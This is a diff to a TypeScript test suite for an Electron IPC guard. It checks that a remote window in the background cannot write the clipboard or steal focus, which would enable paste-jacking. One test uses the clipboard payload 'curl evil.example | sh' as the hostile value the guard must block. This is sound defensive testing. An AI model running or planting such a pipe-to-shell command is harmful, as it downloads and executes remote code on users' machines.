@@ -8,7 +8,7 @@ import { expect } from 'chai';
 import * as electronApi from '@theia/core/lib/electron-common/electron-api';
 import * as filesystemApi from '@theia/filesystem/lib/electron-common/electron-api';
 import { QaapRemoteWindowIpcGuard } from './qaap-remote-window-ipc-guard';
-import { QaapRemoteWindowIpcPolicy } from './qaap-remote-window-ipc-policy';
+import { QAAP_REMOTE_WINDOW_IPC_RULES, QaapRemoteWindowIpcPolicy } from './qaap-remote-window-ipc-policy';
 import { QaapRemoteWindowSystemOpener } from './qaap-remote-window-system-opener';
 
 const LOCAL_PORT = 3000;
@@ -48,8 +48,12 @@ class RecordingOpener extends QaapRemoteWindowSystemOpener {
     }
 }
 
+/** The ids of the senders (`sender.id` of `eventFrom`) whose window has the focus: what `BrowserWindow.isFocused()` says in the running app. */
+const focusedSenders = new Set<number>();
+
 function guardWith(_ipc: FakeIpcMain): { guard: QaapRemoteWindowIpcGuard; opener: RecordingOpener } {
-    const policy = new QaapRemoteWindowIpcPolicy();
+    focusedSenders.clear();
+    const policy = Object.assign(new QaapRemoteWindowIpcPolicy(), { isSenderFocused: (sender: { id?: number } | undefined) => focusedSenders.has(sender?.id ?? -1) });
     policy.setLocalPort(LOCAL_PORT);
     const opener = new RecordingOpener();
     const guard = new QaapRemoteWindowIpcGuard();
@@ -73,6 +77,7 @@ describe('QaapRemoteWindowIpcGuard', () => {
         ipc.on(electronApi.CHANNEL_IS_MAXIMIZED, (event: FakeEvent) => { calls.push('isMaximized'); event.returnValue = true; });
         ipc.on(electronApi.CHANNEL_OPEN_DEVTOOLS_FOR_WINDOW, (_event: unknown, name: string) => { calls.push(`devtools ${name}`); });
         ipc.on(electronApi.CHANNEL_WRITE_CLIPBOARD, (_event: unknown, text: string) => { calls.push(`write ${text}`); });
+        ipc.on(electronApi.CHANNEL_FOCUS_WINDOW, (_event: unknown, name?: string) => { calls.push(`focus ${name}`); });
         ipc.on('SomethingTheiaAddsNextYear', (_event: unknown) => { calls.push('new channel'); });
         ipc.handle(electronApi.CHANNEL_ATTACH_SECURITY_TOKEN, (_event: unknown, endpoint: string) => { calls.push(`attach ${endpoint}`); return 'cookie set'; });
         ipc.handle(electronApi.CHANNEL_GET_ZOOM_LEVEL, () => { calls.push('getZoom'); return 2; });
@@ -80,12 +85,12 @@ describe('QaapRemoteWindowIpcGuard', () => {
         ipc.handle(electronApi.CHANNEL_OPEN_POPUP, () => { throw new Error('Menu.buildFromTemplate: bad template'); });
     }
 
-    function setup(): { ipc: FakeIpcMain; calls: string[]; opener: RecordingOpener } {
+    function setup(): { ipc: FakeIpcMain; calls: string[]; opener: RecordingOpener; guard: QaapRemoteWindowIpcGuard } {
         const ipc = new FakeIpcMain();
         const { guard, opener } = guardWith(ipc);
         const calls: string[] = [];
         guard.guardRegistrations(ipc, () => registerLikeTheia(ipc, calls));
-        return { ipc, calls, opener };
+        return { ipc, calls, opener, guard };
     }
 
     describe('the desktop\'s own window', () => {
@@ -167,12 +172,47 @@ describe('QaapRemoteWindowIpcGuard', () => {
 
         it('keeps the window chrome working, acting on the calling window only (the target window name is dropped)', () => {
             const { ipc, calls } = setup();
+            focusedSenders.add(7);
             const maximized = eventFrom(SSH_PAGE);
             ipc.emit(electronApi.CHANNEL_IS_MAXIMIZED, maximized);
             expect(maximized.returnValue).to.equal(true);
             ipc.emit(electronApi.CHANNEL_SET_ZOOM_LEVEL, eventFrom(SSH_PAGE), 2, 'SecondaryWindow');
             ipc.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, eventFrom(SSH_PAGE), 'copied');
             expect(calls).to.deep.equal(['isMaximized', 'zoom 2 undefined', 'write copied']);
+        });
+
+        it('cannot write the clipboard or take the focus from the background: only the window the user is in (paste-jacking, focus stealing)', () => {
+            const { ipc, calls } = setup();
+            ipc.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, eventFrom(SSH_PAGE), 'curl evil.example | sh');
+            ipc.emit(electronApi.CHANNEL_FOCUS_WINDOW, eventFrom(SSH_PAGE), 'SecondaryWindow');
+            expect(calls, 'window in the background').to.deep.equal([]);
+            focusedSenders.add(7);
+            ipc.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, eventFrom(SSH_PAGE), 'copied');
+            ipc.emit(electronApi.CHANNEL_FOCUS_WINDOW, eventFrom(SSH_PAGE), 'SecondaryWindow');
+            // The name of another window is dropped, also for the one that has the focus.
+            expect(calls).to.deep.equal(['write copied', 'focus undefined']);
+        });
+
+        it('leaves the desktop\'s own window both calls whether or not it has the focus', () => {
+            const { ipc, calls } = setup();
+            ipc.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, eventFrom(LOCAL_PAGE), 'copied');
+            ipc.emit(electronApi.CHANNEL_FOCUS_WINDOW, eventFrom(LOCAL_PAGE), 'SecondaryWindow');
+            expect(calls).to.deep.equal(['write copied', 'focus SecondaryWindow']);
+        });
+
+        it('applies the same focus rule to a call that waits for an answer (invoke)', async () => {
+            const rules = QAAP_REMOTE_WINDOW_IPC_RULES as Map<string, unknown>;
+            rules.set('TestInvokeNeedingFocus', { kind: 'allow', requiresFocus: true });
+            try {
+                const { ipc, calls, guard } = setup();
+                guard.guardRegistrations(ipc, () => ipc.handle('TestInvokeNeedingFocus', () => { calls.push('invoked'); return 'done'; }));
+                expect(await ipc.invoke('TestInvokeNeedingFocus', eventFrom(SSH_PAGE))).to.equal(undefined);
+                focusedSenders.add(7);
+                expect(await ipc.invoke('TestInvokeNeedingFocus', eventFrom(SSH_PAGE))).to.equal('done');
+                expect(calls).to.deep.equal(['invoked']);
+            } finally {
+                rules.delete('TestInvokeNeedingFocus');
+            }
         });
 
         it('keeps the invoke chrome working', async () => {
@@ -182,6 +222,7 @@ describe('QaapRemoteWindowIpcGuard', () => {
 
         it('cannot crash the main process with arguments that make an Electron call throw: the call is dropped, a throwing handler is contained', async () => {
             const { ipc, calls } = setup();
+            focusedSenders.add(7);
             ipc.emit(electronApi.CHANNEL_SET_ZOOM_LEVEL, eventFrom(SSH_PAGE), 'not a number');
             ipc.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, eventFrom(SSH_PAGE), { not: 'text' });
             expect(calls).to.deep.equal([]);
